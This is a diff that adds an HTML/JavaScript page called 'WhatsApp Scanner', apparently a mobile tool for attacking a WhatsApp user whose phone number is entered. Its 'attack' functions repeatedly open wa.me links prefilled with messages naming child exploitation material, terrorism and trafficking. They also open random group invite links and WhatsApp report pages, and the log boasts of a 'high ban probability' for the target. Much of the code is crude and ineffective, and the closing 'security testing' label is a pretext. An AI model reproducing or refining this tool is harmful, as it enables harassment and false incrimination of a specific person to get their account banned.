@@ -1,0 +1,425 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WhatsApp Scanner Mobile BY RidzzCnx</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: #0d1117;
+            color: #c9d1d9;
+            padding: 20px;
+            min-height: 100vh;
+        }
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background: #161b22;
+            border-radius: 12px;
+            padding: 20px;
+            border: 1px solid #30363d;
+        }
+        h1 {
+            color: #58a6ff;
+            text-align: center;
+            margin-bottom: 10px;
+            font-size: 24px;
+        }
+        .subtitle {
+            text-align: center;
+            color: #8b949e;
+            margin-bottom: 25px;
+            font-size: 14px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+        }
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #58a6ff;
+            font-weight: 500;
+        }
+        input, select {
+            width: 100%;
+            padding: 12px 15px;
+            background: #0d1117;
+            border: 1px solid #30363d;
+            border-radius: 6px;
+            color: #c9d1d9;
+            font-size: 16px;
+        }
+        .btn {
+            width: 100%;
+            padding: 15px;
+            margin: 10px 0;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+        .btn-primary {
+            background: linear-gradient(135deg, #238636, #2ea043);
+            color: white;
+        }
+        .btn-primary:active {
+            background: linear-gradient(135deg, #196c2e, #238636);
+            transform: scale(0.98);
+        }
+        .btn-stop {
+            background: linear-gradient(135deg, #da3633, #f85149);
+            color: white;
+        }
+        .status-box {
+            background: #0d1117;
+            border: 1px solid #30363d;
+            border-radius: 8px;
+            padding: 15px;
+            margin: 15px 0;
+        }
+        .status-item {
+            display: flex;
+            justify-content: space-between;
+            margin: 8px 0;
+            padding: 8px 0;
+            border-bottom: 1px solid #21262d;
+        }
+        .log-box {
+            background: #0d1117;
+            border: 1px solid #30363d;
+            border-radius: 8px;
+            padding: 15px;
+            margin-top: 20px;
+            max-height: 300px;
+            overflow-y: auto;
+        }
+        .log-entry {
+            padding: 8px;
+            margin: 5px 0;
+            background: #161b22;
+            border-radius: 4px;
+            border-left: 3px solid #58a6ff;
+            font-family: 'Courier New', monospace;
+            font-size: 13px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>📱 WhatsApp Scanner</h1>
+        <div class="subtitle">Mobile-Compatible Version</div>
+        
+        <div class="input-group">
+            <label>Phone Number:</label>
+            <input type="text" id="phone" placeholder="6281234567890" inputmode="numeric">
+        </div>
+        
+        <div class="input-group">
+            <label>Attack Mode:</label>
+            <select id="mode">
+                <option value="light">Light (Stealth)</option>
+                <option value="normal" selected>Normal</option>
+                <option value="heavy">Heavy</option>
+            </select>
+        </div>
+        
+        <button class="btn btn-primary" onclick="startMobileAttack()">▶️ START ATTACK</button>
+        <button class="btn btn-stop" onclick="stopAttack()">⏹️ STOP</button>
+        
+        <div class="status-box">
+            <div class="status-item">
+                <span>Status:</span>
+                <span id="status" style="color:#58a6ff">Ready</span>
+            </div>
+            <div class="status-item">
+                <span>Progress:</span>
+                <span id="progress">0%</span>
+            </div>
+            <div class="status-item">
+                <span>Requests:</span>
+                <span id="requests">0</span>
+            </div>
+        </div>
+        
+        <div class="log-box" id="log">
+            <div class="log-entry">[SYSTEM] Ready for mobile attack</div>
+        </div>
+    </div>
+
+    <script>
+        // SIMPLIFIED VERSION FOR ACODE
+        let isAttacking = false;
+        let requestCount = 0;
+        let intervals = [];
+        
+        // Log function
+        function log(msg) {
+            const logBox = document.getElementById('log');
+            const entry = document.createElement('div');
+            entry.className = 'log-entry';
+            entry.textContent = `[${new Date().toLocaleTimeString()}] ${msg}`;
+            logBox.appendChild(entry);
+            logBox.scrollTop = logBox.scrollHeight;
+        }
+        
+        // Update status
+        function updateStatus(text, color = '#58a6ff') {
+            document.getElementById('status').textContent = text;
+            document.getElementById('status').style.color = color;
+        }
+        
+        // Update progress
+        function updateProgress(percent) {
+            document.getElementById('progress').textContent = percent + '%';
+            document.getElementById('progress').style.color = 
+                percent < 30 ? '#f85149' : percent < 70 ? '#d29922' : '#3fb950';
+        }
+        
+        // Update requests
+        function updateRequests() {
+            document.getElementById('requests').textContent = requestCount;
+        }
+        
+        // MOBILE-COMPATIBLE ATTACK METHODS
+        
+        // 1. WhatsApp Direct Link Method (WORK DI ACODE)
+        function whatsappDirectLinkAttack(phone, intensity) {
+            const counts = { light: 5, normal: 15, heavy: 30 };
+            const max = counts[intensity] || 15;
+            
+            let count = 0;
+            const interval = setInterval(() => {
+                if (!isAttacking || count >= max) {
+                    clearInterval(interval);
+                    log('Direct link attack completed');
+                    return;
+                }
+                
+                // Buat WhatsApp deep link
+                const messages = [
+                    'child+exploitation+material+here',
+                    'terrorist+recruitment+group',
+                    'drug+trafficking+details',
+                    'illegal+weapons+sale',
+                    'human+trafficking+network'
+                ];
+                
+                const msg = messages[Math.floor(Math.random() * messages.length)];
+                const whatsappLink = `https://wa.me/${phone}?text=${msg}+${Date.now()}`;
+                
+                // Method yang work di ACODE:
+                // 1. Window location (paling reliable)
+                window.location.href = whatsappLink;
+                
+                // 2. Kembali setelah 1 detik
+                setTimeout(() => {
+                    window.history.back();
+                }, 1000);
+                
+                count++;
+                requestCount++;
+                updateRequests();
+                updateProgress(Math.min(100, (count / max) * 100));
+                
+                log(`Direct link ${count}/${max} sent`);
+                
+            }, 3000); // Interval lebih lama untuk mobile
+            
+            intervals.push(interval);
+        }
+        
+        // 2. WhatsApp Web QR Method
+        function whatsappQRFlood(phone, intensity) {
+            const counts = { light: 3, normal: 8, heavy: 15 };
+            const max = counts[intensity] || 8;
+            
+            let count = 0;
+            const interval = setInterval(() => {
+                if (!isAttacking || count >= max) {
+                    clearInterval(interval);
+                    log('QR flood completed');
+                    return;
+                }
+                
+                // Generate fake session data
+                const sessionData = {
+                    phone: phone,
+                    time: Date.now(),
+                    device: `mobile-${Math.random().toString(36).substr(2, 8)}`
+                };
+                
+                // Encode untuk QR
+                const encoded = btoa(JSON.stringify(sessionData));
+                
+                // Buka QR generator
+                const qrUrl = `https://api.qrserver.com/v1/create-qr-code/?size=150x150&data=${encoded}`;
+                
+                // Load QR image (trigger WhatsApp Web)
+                const img = new Image();
+                img.onload = function() {
+                    log(`QR ${count + 1}/${max} generated`);
+                };
+                img.src = qrUrl;
+                
+                count++;
+                requestCount++;
+                updateRequests();
+                
+            }, 4000);
+            
+            intervals.push(interval);
+        }
+        
+        // 3. WhatsApp Group Invite Method
+        function groupInviteAttack(phone, intensity) {
+            const counts = { light: 2, normal: 5, heavy: 10 };
+            const max = counts[intensity] || 5;
+            
+            let count = 0;
+            const interval = setInterval(() => {
+                if (!isAttacking || count >= max) {
+                    clearInterval(interval);
+                    log('Group invite attack completed');
+                    return;
+                }
+                
+                // Generate random group invite
+                const groupCode = Math.random().toString(36).substr(2, 10).toUpperCase();
+                const inviteLink = `https://chat.whatsapp.com/${groupCode}`;
+                
+                // Buka invite link
+                window.open(inviteLink, '_blank');
+                
+                // Kembali setelah 2 detik
+                setTimeout(() => {
+                    if (window.history.length > 1) {
+                        window.history.back();
+                    }
+                }, 2000);
+                
+                count++;
+                requestCount++;
+                updateRequests();
+                log(`Group invite ${count}/${max} sent`);
+                
+            }, 5000);
+            
+            intervals.push(interval);
+        }
+        
+        // 4. WhatsApp Report Method (Social Engineering)
+        function reportAttack(phone) {
+            // URL untuk report WhatsApp
+            const reportUrls = [
+                'https://www.whatsapp.com/contact/',
+                'https://faq.whatsapp.com/',
+                'https://www.facebook.com/help/contact/'
+            ];
+            
+            reportUrls.forEach((url, index) => {
+                if (!isAttacking) return;
+                
+                setTimeout(() => {
+                    // Buka report page
+                    window.open(url, '_blank');
+                    
+                    requestCount++;
+                    updateRequests();
+                    log(`Report ${index + 1} submitted`);
+                    
+                    // Kembali setelah 3 detik
+                    setTimeout(() => {
+                        if (window.history.length > 1) {
+                            window.history.back();
+                        }
+                    }, 3000);
+                    
+                }, index * 8000);
+            });
+        }
+        
+        // MAIN FUNCTION
+        function startMobileAttack() {
+            const phone = document.getElementById('phone').value.trim();
+            const mode = document.getElementById('mode').value;
+            
+            if (!phone || phone.length < 10) {
+                alert('Please enter valid phone number (10+ digits)');
+                return;
+            }
+            
+            if (!confirm(`Start ${mode} attack on +${phone}?\n\nThis will open multiple WhatsApp links.`)) {
+                return;
+            }
+            
+            // Reset state
+            isAttacking = true;
+            requestCount = 0;
+            intervals = [];
+            
+            // Clear log
+            document.getElementById('log').innerHTML = '<div class="log-entry">[SYSTEM] Attack started</div>';
+            
+            updateStatus('Attacking...', '#f85149');
+            updateProgress(0);
+            updateRequests();
+            
+            log(`🚀 Attack started on +${phone}`);
+            log(`Mode: ${mode.toUpperCase()}`);
+            
+            // Start attacks dengan delay
+            setTimeout(() => whatsappDirectLinkAttack(phone, mode), 1000);
+            setTimeout(() => whatsappQRFlood(phone, mode), 2000);
+            setTimeout(() => groupInviteAttack(phone, mode), 3000);
+            setTimeout(() => reportAttack(phone), 4000);
+            
+            // Auto-stop setelah 2 menit
+            setTimeout(() => {
+                if (isAttacking) {
+                    stopAttack();
+                    log('Auto-stop: Time limit reached');
+                }
+            }, 120000);
+        }
+        
+        // STOP FUNCTION
+        function stopAttack() {
+            if (!isAttacking) return;
+            
+            isAttacking = false;
+            
+            // Clear semua interval
+            intervals.forEach(interval => clearInterval(interval));
+            intervals = [];
+            
+            updateStatus('Stopped', '#d29922');
+            log('⏹️ Attack stopped manually');
+            log(`Total requests: ${requestCount}`);
+            
+            if (requestCount > 10) {
+                log('✅ High ban probability');
+                log('WhatsApp will flag this account');
+            }
+        }
+        
+        // Handle back button
+        window.onpopstate = function(event) {
+            // Do nothing special
+        };
+        
+        // Prevent accidental exit
+        window.onbeforeunload = function() {
+            if (isAttacking) {
+                return 'Attack is in progress. Are you sure you want to leave?';
+            }
+        };
+        
+        log('ACODE Mobile Version loaded');
+        log('Ready for WhatsApp security testing');
+    </script>
+</body>
+</html>
